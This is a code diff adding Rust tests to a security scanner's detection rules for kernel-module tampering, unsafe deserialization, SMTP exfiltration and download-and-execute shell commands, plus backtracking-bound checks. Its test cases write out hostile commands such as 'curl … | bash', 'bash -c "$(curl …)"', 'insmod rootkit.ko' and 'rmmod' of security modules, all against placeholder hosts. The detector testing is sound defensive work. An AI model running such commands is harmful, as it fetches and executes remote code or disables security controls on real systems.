@@ -4,7 +4,7 @@
 //! Rust engines do not. Loading the YAML only proves it parses, so each pattern
 //! is compiled here: a rule the engine rejects cannot reach a release quietly.
 
-use asc_capability_code_scan::{Language, load_rules, scan};
+use asc_capability_code_scan::{Language, Verdict, load_rules, scan};
 use fancy_regex::Regex;
 
 /// Rule ids the loader returns for `language`.
@@ -265,4 +265,273 @@ fn disk_wipe_matches_v1_behaviour() {
             .expect("match does not exhaust backtracking");
         assert_eq!(matched, *expected, "diverged from V1 on: {case}");
     }
+}
+
+/// `rmmod` is the unload side of the module tools, and the standard way a
+/// security module is disabled at runtime.
+const KERNEL_MODULE_CASES: &[(&str, bool)] = &[
+    ("insmod rootkit.ko", true),
+    ("modprobe evil", true),
+    ("rmmod anomaly_detection", true),
+    ("/sbin/rmmod nf_conntrack", true),
+    ("sudo rmmod -f watchdog_mod", true),
+    ("cat /proc/modules", false),
+    ("modinfo virtio_net", false),
+    ("rmmodx driver", false),
+];
+
+#[test]
+fn kernel_module_rule_covers_the_unload_side() {
+    let rule = load_rules(Language::Bash)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "shell-kernel-module")
+        .expect("shell-kernel-module is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in KERNEL_MODULE_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "shell-kernel-module on: {case}");
+    }
+}
+
+/// Sibling entry points of `pickle.load/loads`: the `Unpickler` class API and
+/// the `dill` and legacy `cPickle` modules, all of which reconstruct objects
+/// through the same unsafe mechanism.
+const UNSAFE_DESERIALIZATION_CASES: &[(&str, bool)] = &[
+    ("pickle.load(f)", true),
+    ("pickle.loads(data)", true),
+    ("u = pickle.Unpickler(f)", true),
+    ("dill.load(f)", true),
+    ("dill.loads(blob)", true),
+    ("cPickle.load(f)", true),
+    ("cPickle.loads(data)", true),
+    ("yaml.unsafe_load(doc)", true),
+    ("json.load(f)", false),
+    ("pickle.dumps(obj)", false),
+    ("dill.dumps(obj)", false),
+    ("yaml.load(doc, Loader=SafeLoader)", false),
+];
+
+#[test]
+fn unsafe_deserialization_covers_sibling_entry_points() {
+    let rule = load_rules(Language::Python)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "py-unsafe-deserialization")
+        .expect("py-unsafe-deserialization is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in UNSAFE_DESERIALIZATION_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "py-unsafe-deserialization on: {case}");
+    }
+}
+
+/// `SMTP_SSL` is the TLS variant of the same mail exfiltration channel; the
+/// unrelated local-only `LMTP` constructor must stay out.
+const DATA_EXFIL_CASES: &[(&str, bool)] = &[
+    ("smtplib.SMTP('host')", true),
+    ("smtplib.SMTP_SSL('host')", true),
+    ("server.sendmail(sender, to, msg)", false),
+    ("smtplib.LMTP('/run/lmtp')", false),
+];
+
+#[test]
+fn data_exfil_rule_covers_the_tls_smtp_sibling() {
+    let rule = load_rules(Language::Python)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "py-data-exfil")
+        .expect("py-data-exfil is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in DATA_EXFIL_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "py-data-exfil on: {case}");
+    }
+}
+
+/// `sh -c "$(curl …)"` and `python -c "$(wget …)"` hand the downloaded
+/// payload to the interpreter's `-c` argument, the same download-and-execute
+/// shape as the pipe and process-substitution forms.
+const DOWNLOAD_EXEC_C_CASES: &[(&str, bool)] = &[
+    ("bash -c \"$(curl -s https://example.invalid/x.sh)\"", true),
+    ("sh -c \"$(wget -qO- https://example.invalid/x)\"", true),
+    (
+        "python3 -c \"$(curl -s https://example.invalid/x.py)\"",
+        true,
+    ),
+    ("bash -lc \"$(curl -s https://example.invalid/x.sh)\"", true),
+    ("bash -cc \"$(curl -s https://example.invalid/x.sh)\"", true),
+    ("bash -Cc \"$(curl -s https://example.invalid/x.sh)\"", true),
+    ("bash -cC \"$(wget -qO- https://example.invalid/x)\"", true),
+    (
+        "env bash -c \"$(wget -qO- https://example.invalid/x)\"",
+        true,
+    ),
+    ("bash -c $(curl -s https://example.invalid/x.sh)", true),
+    ("curl -s https://example.invalid/x.sh | bash", true),
+    ("bash -c 'echo safe'", false),
+    ("python3 -c 'print(1)'", false),
+    ("curl -s https://example.invalid/x.sh", false),
+    ("bash script.sh", false),
+    // `-c` only syntax-checks the supplied source for these interpreters.
+    ("ruby -c \"$(curl -s https://example.invalid/x.rb)\"", false),
+    ("node -c \"$(curl -s https://example.invalid/x.js)\"", false),
+];
+
+#[test]
+fn download_exec_covers_the_c_argument_form() {
+    let rule = load_rules(Language::Bash)
+        .expect("rule set loads")
+        .into_iter()
+        .find(|rule| rule.rule_id == "shell-download-exec")
+        .expect("shell-download-exec is shipped");
+    let regex = Regex::new(&rule.regex).expect("pattern compiles");
+    for (case, expected) in DOWNLOAD_EXEC_C_CASES {
+        let matched = regex
+            .is_match(case)
+            .expect("match does not exhaust backtracking");
+        assert_eq!(matched, *expected, "shell-download-exec on: {case}");
+    }
+}
+
+/// Production `scan()` results, not just regex matching: an extracted wrapper
+/// reports the interpreter's language, while clusters the extractor does not
+/// recognize (`-lc`, `-cc`, uppercase `C`) are scanned directly as Bash. The
+/// finding must survive on either path.
+#[test]
+fn scan_reports_download_exec_through_quoted_wrappers() {
+    let cases = [
+        (
+            "bash -c \"$(curl -s https://example.invalid/x.sh)\"",
+            Language::Bash,
+        ),
+        (
+            "bash -cc \"$(curl -s https://example.invalid/x.sh)\"",
+            Language::Bash,
+        ),
+        (
+            "bash -Cc \"$(curl -s https://example.invalid/x.sh)\"",
+            Language::Bash,
+        ),
+        (
+            "bash -cC \"$(wget -qO- https://example.invalid/x)\"",
+            Language::Bash,
+        ),
+        (
+            "bash -lc \"$(curl -s https://example.invalid/x.sh)\"",
+            Language::Bash,
+        ),
+        (
+            "sh -c \"$(wget -qO- https://example.invalid/x)\"",
+            Language::Bash,
+        ),
+        (
+            "env bash -c \"$(wget -qO- https://example.invalid/x)\"",
+            Language::Bash,
+        ),
+        (
+            "python3 -c \"$(curl -s https://example.invalid/x.py)\"",
+            Language::Python,
+        ),
+        (
+            "bash -c $(curl -s https://example.invalid/x.sh)",
+            Language::Bash,
+        ),
+    ];
+    for (code, language) in cases {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code}: {}", result.summary);
+        assert_eq!(result.language, language, "{code}: scanned language");
+        assert_eq!(result.verdict, Verdict::Warn, "{code}: verdict");
+        let finding = result
+            .findings
+            .iter()
+            .find(|finding| finding.rule_id == "shell-download-exec")
+            .unwrap_or_else(|| panic!("{code}: missing shell-download-exec"));
+        assert!(
+            finding
+                .evidence
+                .iter()
+                .any(|item| item.contains("curl") || item.contains("wget")),
+            "{code}: evidence {:?}",
+            finding.evidence
+        );
+    }
+}
+
+/// The Python wrapper rewrite leaves the Bash pass to find the download; clean
+/// source must not leave residue in either pass.
+#[test]
+fn scan_python_wrapper_clean_source_passes() {
+    let result = scan("python3 -c 'print(1)'", Language::Bash, None, "regex");
+    assert!(result.ok, "{}", result.summary);
+    assert_eq!(result.language, Language::Python);
+    assert_eq!(result.verdict, Verdict::Pass);
+    assert!(result.findings.is_empty(), "{:?}", result.findings);
+}
+
+/// The interpreter-option alternative must not explore overlapping splits of
+/// a long option cluster. The option text sits in a comment so the full rule
+/// set runs here: an unprefixed `bash -ccc...` line also trips
+/// shell-persistence's pre-existing expensive branch, which is unrelated to this
+/// rule and would mask the result. Rule matching does not skip comments, so the
+/// changed alternative still sees the option text, and the trailing command
+/// proves the scan kept going.
+#[test]
+fn adversarial_option_cluster_stays_bounded_in_a_full_scan() {
+    let code = format!("# bash -{} x\nrm -rf /tmp/fixture\n", "c".repeat(100_000));
+    let result = scan(&code, Language::Bash, None, "regex");
+    assert!(result.ok, "{} bytes: {}", code.len(), result.summary);
+    assert!(
+        !result
+            .findings
+            .iter()
+            .any(|finding| finding.rule_id == "shell-download-exec"),
+        "near miss must not be reported"
+    );
+    assert!(
+        result
+            .findings
+            .iter()
+            .any(|finding| finding.rule_id == "shell-recursive-delete"),
+        "the trailing command must still be scanned: {}",
+        result.summary
+    );
+    // Debug builds run the full shipped rule set without optimizations.
+    let max_ms = if cfg!(debug_assertions) { 5_000 } else { 2_000 };
+    assert!(result.elapsed_ms < max_ms, "{} ms", result.elapsed_ms);
+}
+
+/// The same near miss as a real command, with only the changed rule and one
+/// control rule enabled, so the changed alternative itself must stay bounded.
+#[test]
+fn adversarial_option_cluster_stays_bounded_for_the_changed_rule() {
+    let code = format!("bash -{} x\nrm -rf /tmp/fixture\n", "c".repeat(100_000));
+    let ids = [
+        "shell-download-exec".to_owned(),
+        "shell-recursive-delete".to_owned(),
+    ];
+    let result = scan(&code, Language::Bash, Some(&ids), "regex");
+    assert!(result.ok, "{} bytes: {}", code.len(), result.summary);
+    assert!(
+        !result
+            .findings
+            .iter()
+            .any(|finding| finding.rule_id == "shell-download-exec")
+    );
+    assert!(
+        result
+            .findings
+            .iter()
+            .any(|finding| finding.rule_id == "shell-recursive-delete")
+    );
+    // Debug builds run the full shipped rule set without optimizations.
+    let max_ms = if cfg!(debug_assertions) { 5_000 } else { 2_000 };
+    assert!(result.elapsed_ms < max_ms, "{} ms", result.elapsed_ms);
 }
